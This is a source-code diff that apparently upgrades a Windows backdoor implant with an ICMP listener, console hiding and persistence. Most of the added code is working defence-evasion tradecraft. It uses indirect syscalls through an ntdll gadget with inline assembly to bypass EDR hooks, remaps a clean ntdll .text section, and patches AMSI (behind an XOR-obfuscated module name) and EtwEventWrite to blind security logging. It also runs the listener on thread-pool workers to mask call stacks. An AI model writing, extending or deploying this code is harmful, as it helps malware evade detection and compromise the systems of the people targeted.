@@ -122,13 +122,66 @@
 
   #define RCAST(T, call) ((T)(void *)(call))
 
-  /* --- ntdll unhooking — remap clean .text from disk --- */
+  /* --- Indirect syscalls — bypass EDR hooks without touching ntdll memory --- */
+
+  static DWORD _extract_ssn(BYTE *stub) {
+      /* Clean ntdll stub: 4C 8B D1 B8 <ssn32> ... 0F 05 C3 */
+      if (stub[0] == 0x4C && stub[1] == 0x8B && stub[2] == 0xD1 && stub[3] == 0xB8)
+          return *(DWORD *)(stub + 4);
+      return (DWORD)-1;
+  }
+
+  static BYTE *_find_syscall_gadget(HMODULE mod) {
+      IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)mod;
+      IMAGE_NT_HEADERS *nt  = (IMAGE_NT_HEADERS *)((BYTE *)mod + dos->e_lfanew);
+      IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+      for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+          if (sec[i].Name[0] == '.' && sec[i].Name[1] == 't') {
+              BYTE *start = (BYTE *)mod + sec[i].VirtualAddress;
+              DWORD size  = sec[i].Misc.VirtualSize;
+              for (DWORD j = 0; j + 2 < size; j++) {
+                  if (start[j] == 0x0F && start[j+1] == 0x05 && start[j+2] == 0xC3)
+                      return start + j;
+              }
+          }
+      }
+      return NULL;
+  }
+
+  /* NtProtectVirtualMemory via indirect syscall — return address is in ntdll */
+  static LONG _isyscall_protect(DWORD ssn, BYTE *gadget,
+                                HANDLE proc, PVOID *base, PSIZE_T size,
+                                ULONG prot, PULONG old_prot) {
+      LONG status;
+      register PSIZE_T _r8 __asm__("r8") = size;
+      register ULONG   _r9 __asm__("r9") = prot;
+      __asm__ __volatile__(
+          "mov %%rcx, %%r10\n\t"
+          "mov %[oldp], %%r11\n\t"
+          "sub $0x38, %%rsp\n\t"
+          "mov %%r11, 0x20(%%rsp)\n\t"
+          "call *%[gad]\n\t"
+          "add $0x38, %%rsp"
+          : "=a"(status)
+          : "a"((ULONG_PTR)ssn),
+            "c"(proc), "d"(base),
+            "r"(_r8), "r"(_r9),
+            [oldp] "r"((ULONG_PTR)old_prot),
+            [gad]  "r"(gadget)
+          : "r10", "r11", "memory"
+      );
+      return status;
+  }
+
+  static DWORD  g_ssn_protect;
+  static BYTE  *g_syscall_gadget;
+
+  /* --- ntdll unhooking — remap clean .text via indirect syscall --- */
 
   static void _win_unhook_ntdll(void) {
       HMODULE hooked = GetModuleHandleA("ntdll.dll");
       if (!hooked) return;
 
-      /* Map clean ntdll from System32 as SEC_IMAGE (proper relocation) */
       wchar_t syspath[MAX_PATH];
       GetSystemDirectoryW(syspath, MAX_PATH);
       wchar_t fullpath[MAX_PATH];
@@ -144,12 +197,41 @@
       CloseHandle(hMap);
       if (!clean) return;
 
-      /* Use NtProtectVirtualMemory from CLEAN copy (bypasses userland hooks) */
-      fn_NtProtectVirtualMemory cleanPVM = RCAST(fn_NtProtectVirtualMemory,
-          _resolve_base(clean, H_NtProtectVirtualMemory));
-      if (!cleanPVM) { UnmapViewOfFile(clean); return; }
+      /* Extract SSN from clean copy + find syscall gadget in loaded ntdll */
+      FARPROC cleanFunc = _resolve_base(clean, H_NtProtectVirtualMemory);
+      if (!cleanFunc) { UnmapViewOfFile(clean); return; }
+      DWORD ssn = _extract_ssn((BYTE *)cleanFunc);
+      BYTE *gadget = _find_syscall_gadget(hooked);
 
-      /* Find and overwrite .text section */
+      if (ssn == (DWORD)-1 || !gadget) {
+          /* Fallback: call clean copy directly if indirect syscall fails */
+          fn_NtProtectVirtualMemory cleanPVM = RCAST(fn_NtProtectVirtualMemory, cleanFunc);
+          IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)hooked;
+          IMAGE_NT_HEADERS *nt  = (IMAGE_NT_HEADERS *)((BYTE *)hooked + dos->e_lfanew);
+          IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+          for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+              if (sec[i].Name[0] == '.' && sec[i].Name[1] == 't' &&
+                  sec[i].Name[2] == 'e' && sec[i].Name[3] == 'x' &&
+                  sec[i].Name[4] == 't') {
+                  BYTE *ht = (BYTE *)hooked + sec[i].VirtualAddress;
+                  BYTE *ct = clean + sec[i].VirtualAddress;
+                  DWORD ts = sec[i].Misc.VirtualSize;
+                  PVOID ba = ht; SIZE_T rg = ts; ULONG op;
+                  cleanPVM((HANDLE)-1, &ba, &rg, PAGE_EXECUTE_READWRITE, &op);
+                  memcpy(ht, ct, ts);
+                  cleanPVM((HANDLE)-1, &ba, &rg, op, &op);
+                  break;
+              }
+          }
+          UnmapViewOfFile(clean);
+          return;
+      }
+
+      /* Save for later use (AMSI/ETW fallback patches) */
+      g_ssn_protect = ssn;
+      g_syscall_gadget = gadget;
+
+      /* Unhook via indirect syscall — return address lands in ntdll .text */
       IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)hooked;
       IMAGE_NT_HEADERS *nt  = (IMAGE_NT_HEADERS *)((BYTE *)hooked + dos->e_lfanew);
       IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
@@ -163,9 +245,11 @@
               PVOID base_addr   = hooked_text;
               SIZE_T region     = text_size;
               ULONG old_prot;
-              cleanPVM((HANDLE)-1, &base_addr, &region, PAGE_EXECUTE_READWRITE, &old_prot);
+              _isyscall_protect(ssn, gadget, (HANDLE)-1, &base_addr,
+                                &region, PAGE_EXECUTE_READWRITE, &old_prot);
               memcpy(hooked_text, clean_text, text_size);
-              cleanPVM((HANDLE)-1, &base_addr, &region, old_prot, &old_prot);
+              _isyscall_protect(ssn, gadget, (HANDLE)-1, &base_addr,
+                                &region, old_prot, &old_prot);
               break;
           }
       }
@@ -278,9 +362,17 @@
       }
   }
 
-  /* Fallback: mem-patch via unhooked NtProtectVirtualMemory (if HW BPs fail) */
+  /* Fallback: mem-patch via indirect syscall (preferred) or unhooked ntdll */
+  static void _win_vprot(PVOID *addr, PSIZE_T sz, ULONG prot, PULONG old) {
+      if (g_syscall_gadget && g_ssn_protect != (DWORD)-1)
+          _isyscall_protect(g_ssn_protect, g_syscall_gadget,
+                            (HANDLE)-1, addr, sz, prot, old);
+      else if (pNtProtectVirtualMemory)
+          pNtProtectVirtualMemory((HANDLE)-1, addr, sz, prot, old);
+  }
+
   static void _win_patch_amsi_fallback(void) {
-      if (!pNtProtectVirtualMemory) return;
+      if (!pNtProtectVirtualMemory && !g_syscall_gadget) return;
       char m[] = { 'a'^0x41, 'm'^0x41, 's'^0x41, 'i'^0x41, '.'^0x41,
                    'd'^0x41, 'l'^0x41, 'l'^0x41, 0 };
       for (int i = 0; m[i]; i++) m[i] ^= 0x41;
@@ -292,22 +384,22 @@
       PVOID addr = target;
       SIZE_T sz = sizeof(p);
       ULONG old;
-      pNtProtectVirtualMemory((HANDLE)-1, &addr, &sz, PAGE_EXECUTE_READWRITE, &old);
+      _win_vprot(&addr, &sz, PAGE_EXECUTE_READWRITE, &old);
       memcpy(target, p, sizeof(p));
-      pNtProtectVirtualMemory((HANDLE)-1, &addr, &sz, old, &old);
+      _win_vprot(&addr, &sz, old, &old);
   }
 
   static void _win_patch_etw_fallback(void) {
-      if (!pNtProtectVirtualMemory) return;
+      if (!pNtProtectVirtualMemory && !g_syscall_gadget) return;
       FARPROC target = _resolve("ntdll.dll", H_EtwEventWrite);
       if (!target) return;
       unsigned char p[] = { 0x31, 0xC0, 0xC3 };
       PVOID addr = target;
       SIZE_T sz = sizeof(p);
       ULONG old;
-      pNtProtectVirtualMemory((HANDLE)-1, &addr, &sz, PAGE_EXECUTE_READWRITE, &old);
+      _win_vprot(&addr, &sz, PAGE_EXECUTE_READWRITE, &old);
       memcpy(target, p, sizeof(p));
-      pNtProtectVirtualMemory((HANDLE)-1, &addr, &sz, old, &old);
+      _win_vprot(&addr, &sz, old, &old);
   }
 
   /* Sleep-time key encryption typedefs (implementation after globals) */
@@ -2192,6 +2284,12 @@ static void icmp_listener(int debug) {
 
 #ifdef _WIN32
 
+/* Thread pool callback — listener runs with natural ntdll!TppWorkerThread stack */
+static VOID CALLBACK _win_tp_listener(PTP_CALLBACK_INSTANCE inst, PVOID ctx, PTP_WORK work) {
+    (void)inst; (void)work;
+    icmp_listener(*(int *)ctx);
+}
+
 static void _win_sleep_secure(DWORD ms) {
     fn_CryptProtectMemory pProtect = RCAST(fn_CryptProtectMemory,
         _resolve("crypt32.dll", H_CryptProtectMemory));
@@ -2255,9 +2353,15 @@ int main(int argc, char *argv[]) {
         stealth_hide_console();
         stealth_persist();
     }
-    /* Main loop: DPAPI-encrypted keys during sleep intervals */
+    /* Main loop: thread pool for natural call stack, DPAPI sleep encryption */
+    PTP_WORK tp_work = CreateThreadpoolWork(_win_tp_listener, &debug, NULL);
     while (1) {
-        icmp_listener(debug);
+        if (tp_work) {
+            SubmitThreadpoolWork(tp_work);
+            WaitForThreadpoolWorkCallbacks(tp_work, FALSE);
+        } else {
+            icmp_listener(debug);
+        }
         _win_sleep_secure(5000);
     }
     return 0;
